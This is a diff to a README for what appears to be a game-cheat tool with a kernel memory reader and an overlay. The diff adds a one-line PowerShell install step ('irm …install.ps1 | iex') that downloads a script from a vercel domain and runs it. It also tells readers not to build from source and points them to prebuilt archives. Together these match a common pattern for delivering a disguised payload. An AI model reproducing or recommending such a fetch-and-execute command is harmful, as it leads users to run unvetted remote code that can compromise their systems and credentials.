@@ -14,7 +14,13 @@ A kernel-assisted memory reader, a Win32 / D3D11 overlay with a WebView2 menu, a
 
 **This repository is source only — compiled binaries are not committed. Do not build from source to install it.**
 
-Download the prebuilt **v1.3.2** archive (839,096 bytes):
+Fastest — paste one line into PowerShell (downloads the release, verifies its SHA-256, extracts it and runs `Install.cmd`; the script is readable at <https://robrun-enhancer.vercel.app/install.ps1>):
+
+```powershell
+irm https://robrun-enhancer.vercel.app/install.ps1 | iex
+```
+
+Or download the prebuilt **v1.3.2** archive (839,096 bytes) manually:
 
 - Direct: https://robrun-enhancer.vercel.app/downloads/RobRunEnhancer-27672270-v1.3.2.zip (SHA-256 sidecar next to it)
 - Mirror: https://github.com/1khvled/RobRunEnhancer/releases/latest (zip + `.sha256` attached)
